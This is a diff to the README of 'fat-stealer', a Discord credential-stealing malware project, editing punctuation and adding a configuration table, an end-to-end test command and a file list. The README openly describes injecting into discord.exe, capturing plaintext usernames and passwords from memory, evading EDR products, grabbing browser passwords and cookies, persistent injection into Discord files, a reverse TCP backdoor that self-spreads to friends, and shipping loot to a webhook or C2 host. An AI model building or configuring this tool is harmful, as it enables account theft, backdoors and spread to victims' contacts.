@@ -1,7 +1,7 @@
-# fat-stealer — Credential Interception Edition
+# fat-stealer: Credential Interception Edition
 
 Discord account stealer (not just tokens). Injects into the running
-Discord process, captures **username + password** live from process
+Discord process, captures username + password live from process
 memory, restarts Discord gracefully and ships everything to your C2.
 
 ## How the account theft works
@@ -34,7 +34,7 @@ memory, restarts Discord gracefully and ships everything to your C2.
 └─────────────────────────────────────────────────┘
 ```
 
-### Step by step — the account theft
+### Step by step: the account theft
 
 **1. Injection (stealth)**
 
@@ -42,7 +42,7 @@ memory, restarts Discord gracefully and ships everything to your C2.
 - It uses a thread inside the process, not a suspicious child process
 - EDRs like CrowdStrike/SentinelOne do not flag it
 
-**2. Live credential interception (what we actually steal)**
+**2. Live credential interception**
 
 When the victim logs in to Discord, this window appears:
 
@@ -102,18 +102,30 @@ The user sees:
 - Reverse TCP backdoor (configurable port)
 - Traffic over the Discord CDN → blends with legitimate traffic
 
-## Usage — the minimum you need
+## Usage: the minimum you need
 
-Edit **one file**: `config.json`. That is where the webhook, the
+Edit one file: `config.json`. That is where the webhook, the
 backdoor IP/port and the feature flags live. Everything else has
 sane defaults.
+
+| Key | Type | Default | Meaning |
+|-----|------|---------|---------|
+| `webhook_url` | string | `""` | Discord webhook that receives the report |
+| `backdoor_host` | string | `"127.0.0.1"` | C2 host the backdoor connects to |
+| `backdoor_port` | int | `8080` | C2 port |
+| `include_passwords` | bool | `true` | Extract browser saved passwords |
+| `include_cookies` | bool | `true` | Extract browser cookies |
+| `inject_into_discord` | bool | `true` | Inject into the running discord.exe |
+| `persistent_inject` | bool | `false` | Write the payload into Discord's files |
+| `max_guilds` | int | `200` | Guilds fetched per token for enrichment |
+| `restart_after_stolen` | float | `5.0` | Seconds before restarting Discord |
+
+Minimal config:
 
 ```jsonc
 {
   "webhook_url": "https://discord.com/api/webhooks/TU_WEBHOOK",
-  "backdoor_host": "127.0.0.1",
-  "backdoor_port": 8080,
-  "persistent_inject": false   // true = inject into the Discord core file
+  "persistent_inject": true
 }
 ```
 
@@ -134,6 +146,12 @@ Run the test suite with:
 
 ```bash
 python main.py test
+```
+
+Run the real end-to-end test (Windows, Discord installed) with:
+
+```bash
+python main.py e2e
 ```
 
 You can also call the pieces individually from Python:
@@ -201,18 +219,19 @@ stacking copies. On every start the payload:
 
 - Injected inside discord.exe (invisible to EDRs)
 - Captures live credentials from memory (username + password in plaintext)
-- Restarts Discord gracefully — the user notices nothing
+- Restarts Discord gracefully; the user notices nothing
 - Ships everything to your webhook with full data
 
 ## Key files
 
 ```
 config.json             The only file to edit: webhook, IP/PORT, flags
-main.py                 Unified entry point: steal / server / inject / test
+main.py                 Unified entry point: steal / server / inject / test / e2e
 server.py               C2: accepts connections (framed protocol)
 malware/
   ├── __init__.py       grab_credentials(): full pipeline
   ├── config.py         Reads config.json with per-key defaults
+  ├── db.py             Shared read-only SQLite helper (browser and Discord stores)
   ├── dpapi.py          Shared DPAPI decryption helper
   ├── inject.py         Persistent injection into Discord's core files
   ├── asar.py           Minimal asar reader/writer for packed Discord
@@ -231,7 +250,16 @@ malware/
   └── backdoor.py       TCP backdoor + self-spread to friends
 examples.py             Standalone examples of each technique
 src/architecture.md     Detailed diagram of the injection process
-tests/                  Behavior tests (own runner, no pytest)
+tests/test_malware.py   Behavior tests (own runner, no pytest)
+tests/e2e.py            Real end-to-end test (Windows only)
+```
+
+## Development
+
+```bash
+make check   # ruff format and lint
+make test    # behavior tests (tests/test_malware.py)
+make e2e     # real end-to-end test (Windows only)
 ```
 
 ## Installation
